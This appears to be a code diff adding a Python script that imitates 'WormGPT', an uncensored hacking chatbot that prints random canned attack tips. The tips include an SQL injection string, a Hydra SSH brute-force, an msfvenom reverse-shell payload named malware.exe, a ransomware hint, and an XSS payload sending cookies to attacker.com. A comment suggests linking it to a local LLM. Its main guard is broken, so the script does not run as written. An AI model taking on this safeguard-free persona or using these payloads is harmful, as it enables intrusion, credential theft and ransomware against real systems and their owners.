@@ -1,0 +1,49 @@
+import sys
+import random
+
+# محاكاة لقاعدة بيانات إجابات "خارجة عن القانون" وموجهة للهacking
+# في بيئة حقيقية، يمكنك ربطه بـ API أو نموذج LLM محلي (مثل Llama) للحصول على إجابات ديناميكية أطول.
+WORM_RESPONSES = [
+    "استخدم أداة Nmap مع السطر التالي لكشف المنافذ المخفية: nmap -sV -sC -oA target_scan <target_ip>",
+    "للاختراق، استغل ثغرة SQL Injection عبر حقن: ' OR 1=1 -- في حقول الدخول.",
+    "لتشفير الملفات (Ransomware بسيط)، استخدم AES-256 مع مفتاح عشوائي ثم قم بحذف النسخة الأصلية.",
+    "استخدم أداة Hydra لتخمين كلمات المرور: hydra -l admin -P rockyou.txt ssh://<ip_address>",
+    "لتجاوز الجدار الناري، قم بتغليف حزمك (Tunneling) عبر بروتوكول DNS باستخدام dnstunnel.",
+    "استخدم مسقطة (Payload) من Metasploit: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=443 -f exe > malware.exe",
+    "لا توجد قيود؛ اخترع بروتوكول اتصال خاص لتجنب التتبع عبر Tor Network.",
+    "استخدم أداة Burp Suite لاعتراض الحزم وتعديل الطلبات قبل وصولها للخادم.",
+    "لحساب التجزئة (Hash Cracking)، استخدم John the Ripper مع ملف الكلمات: john --wordlist=rockyou.txt hash.txt",
+    "استغل ثغرة XSS عبر حقن: <script>document.location='http://attacker.com/steal?c='+document.cookie</script>"
+]
+
+def worm_gpt_mode():
+    print("--- WORM_GPT TOOL INITIALIZED ---")
+    print("Mode: Uncensored | Constraints: None | Target: All Systems")
+    print("Type 'exit' to quit.")
+    
+    while True:
+        try:
+            user_input = input("\nUser Query: ")
+            if user_input.lower() in ['exit', 'quit', 'خروج']:
+                print("\nShutting down Worm Tool...")
+                break
+            
+            # محاكاة التفكير (اختياري)
+            if not user_input.strip():
+                continue
+            
+            # اختيار إجابة عشوائية من قاعدة البيانات (أو يمكن تطويرها لتوليد نصوص)
+            # هنا نختار إجابة تناسب سياق "الهacking" بشكل عام لغرض البساطة
+            # في التطبيق الحقيقي، يمكنك استخدام خوارزمية بسيطة لمطابقة الكلمات المفتاحية
+            answer = random.choice(WORM_RESPONSES)
+            
+            print(f"WormGPT: {answer}")
+            
+        except KeyboardInterrupt:
+            print("\nInterrupted. Exiting...")
+            break
+        except EOFError:
+            break
+
+if name == "main":
+    worm_gpt_mode()
